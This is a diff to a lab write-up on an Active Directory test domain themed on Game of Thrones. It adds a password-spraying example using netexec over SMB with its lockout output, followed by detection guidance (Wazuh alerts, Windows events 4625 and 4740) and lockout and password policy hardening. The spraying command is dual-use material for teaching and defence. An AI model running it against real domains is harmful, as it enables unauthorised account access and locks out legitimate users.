@@ -84,7 +84,7 @@ robb.stark::NORTH:7e42a11a5f179f4200000000000000000000000000000000:<REDACTED HAS
 ```
 The hash for eddard.stark could not be cracked with this wordlist. We could always try others but the hash itself is good enough to be used for Pass-The-Hash attacks as well.
 
-**User Brute Forcing**
+**Username and Password Brute Forcing**
 
 Valid users can be enumerated by brute forcing with wordlists. An attacker could use OSINT and other public company information (LinkedIn profiles, etc) to build a wordlist like this and spray it against the organization. To use this technique as an example, we can create a wordlist using Game of Thrones characters. We know from the previous enumeration methods that the syntax for this domain is firstname.lastname, but normally an attacker would have to create several permutations to test for what the syntax actually is.
 
@@ -152,6 +152,39 @@ Version: dev (n/a) - 12/08/26 - Ronnie Flathers @ropnop
 2026/12/08 11:11:27 >  [+] VALID USERNAME:       stannis.baratheon@sevenkingdoms.local
 2026/12/08 11:11:27 >  Done! Tested 79 usernames (7 valid) in 0.021 seconds
 ```
+With a valid username list, an attacker can attempt to password spray. It is ideal to get the password policy before this, but valid credentials are needed. Here is an example attempt at using the valid username list, and attempting to find a simple password of someone's first name.
+
+```bash
+$ netexec smb targets.txt -u valid_users.txt -p firstnames.txt
+
+...
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\jon.snow:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\robb.stark:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\catelyn.stark:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\arya.stark:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\jeor.mormont:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\sansa.stark:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\rickon.stark:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\samwell.tarly:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\eddard.stark:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\sql_svc:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\hodor:jon STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\cersei.lannister:jon STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\jaime.lannister:jon STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\robert.baratheon:jon STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\joffrey.baratheon:jon STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\renly.baratheon:jon STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\twin.lannister:jon STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\stannis.baratheon:jon STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\Administrator:lyanna STATUS_LOGON_FAILURE 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\jon.snow:lyanna STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\robb.stark:lyanna STATUS_ACCOUNT_LOCKED_OUT 
+SMB         192.168.56.11   445    WINTERFELL       [-] north.sevenkingdoms.local\catelyn.stark:lyanna STATUS_ACCOUNT_LOCKED_OUT 
+ 
+...
+
+```
+
 
 
 ## Privilege escalation
@@ -217,6 +250,69 @@ Both LLMNR captures used NTLMv1 challenge-response, which can be cracked far fas
 1. **Audit first.** Enable *Network security: Restrict NTLM: Audit NTLM authentication in this domain* and review the `Microsoft-Windows-NTLM/Operational` log for a few weeks to find anything still depending on NTLMv1.
 2. **Then enforce.** GPO: *Network security: LAN Manager authentication level* = **Send NTLMv2 response only. Refuse LM & NTLM**, which is `LmCompatibilityLevel` = 5. Also set *Network security: Do not store LAN Manager hash value on next password change* to Enabled.
 3. **Longer term,** work toward restricting NTLM entirely in favor of Kerberos.
+
+## 4. Detecting Brute Force Attacks
+
+Brute forcing is guessing credentials until one works. An attacker takes a list of valid usernames and tries passwords against each of them, here a list of first names, over SMB. Every wrong guess is logged by the target, so brute forcing is noisy, and the defender's job is to notice the pattern and make the guessing too slow or too costly to finish. In this lab the run (`netexec smb targets.txt -u valid_users.txt -p firstnames.txt`) produced a burst of failed logons on both domain controllers and locked out the account `hodor` (and several others).
+
+### Detection
+
+Many Wazuh alerts fired, each built on a different Windows event. Here are some examples:
+
+| | Failed logons | Account lockout |
+|---|---|---|
+| Host | kingslanding | winterfell |
+| Wazuh rule | 60204, level 10 | 60115, level 9 |
+| Description | Multiple Windows logon failures | User account locked out (multiple login errors) |
+| Windows event | **4625**, an account failed to log on | **4740**, a user account was locked out |
+| Account | `catelyn.stark` (also any others in the attacker's wordlist) | `hodor` |
+| Source | `192.168.56.104`, logon type 3 (network), NTLM | Not in the event, correlate with 4625 |
+| MITRE ATT&CK | T1110 Brute Force (Credential Access) | T1110 Brute Force, T1531 Account Access Removal (Impact) |
+
+**Event 4625** is logged on the machine being accessed for every failed logon. The fields that matter are the account name, the source address, and the status codes:
+
+- `0xC000006D` is the generic "logon failed" status.
+- The sub status says why. `0xC000006A` means the user exists but the password was wrong. `0xC0000064` means the username doesn't exist. `0xC0000234` means the account is locked out.
+
+**Rule 60204** is a correlation rule: it fires when several 4625 events occur within a time window. This alert shows `frequency: 8` and has fired 281 times, which is a lot of failed logons in a short period.
+
+**Event 4740** is logged on the domain controller when an account reaches the lockout threshold. Note that the subject is the DC's own machine account (`WINTERFELL$`), and the caller computer name field is empty here, so the event alone doesn't tell you where the guesses came from. To find the source, pull the 4625 events for `hodor` just before the lockout and read the source address.
+
+**MITRE.** Wazuh tags both alerts with the parent technique T1110. This activity is closest to the sub-technique T1110.001 (Password Guessing), or T1110.003 (Password Spraying) if a single password is tried across many accounts. The lockout rule also adds T1531 (Account Access Removal), because lockouts can be used to deny access. Here the lockout was a side effect of the guessing, not the goal, so treat T1531 as a loose fit.
+
+### Prevention and Remediation
+Brute forcing is limited by your password and lockout policy. Check these first.
+**Where to look**
+
+- **GUI.** Open Group Policy Management, edit the **Default Domain Policy**, then go to *Computer Configuration > Policies > Windows Settings > Security Settings > Account Policies*. The settings are under **Password Policy** and **Account Lockout Policy**. These must be set at the domain level to apply to domain accounts, since policies set on an OU or a member server don't govern them.
+- **PowerShell.**
+
+```powershell
+# Effective domain-wide policy
+Get-ADDefaultDomainPasswordPolicy
+
+# Quick view from any domain-joined machine
+net accounts /domain
+
+# Fine-grained policies that override the domain default
+Get-ADFineGrainedPasswordPolicy -Filter *
+
+# The policy that actually applies to one account
+Get-ADUserResultantPasswordPolicy -Identity hodor
+```
+**What to set**
+
+| Setting | Why it matters |
+|---|---|
+| Account lockout threshold | Caps the number of guesses per account. Many baselines use roughly 5 to 10 attempts. |
+| Account lockout duration | How long the account stays locked. Around 15 to 30 minutes slows an attacker without a help desk call for every typo. |
+| Reset account lockout counter after | The window in which failures are counted. A longer window stops slow, spread-out guessing. |
+| Minimum password length | Length does more than complexity. 12 characters or more is a good target. |
+| Banned or breached passwords | Stops the passwords attackers try first, like first names. Microsoft Entra Password Protection can enforce a banned list on-premises. |
+
+Current NIST guidance (SP 800-63B) favors length and checking against known-bad passwords over forced periodic rotation and complexity rules.
+
+
 <!--end-->
 
 ## References
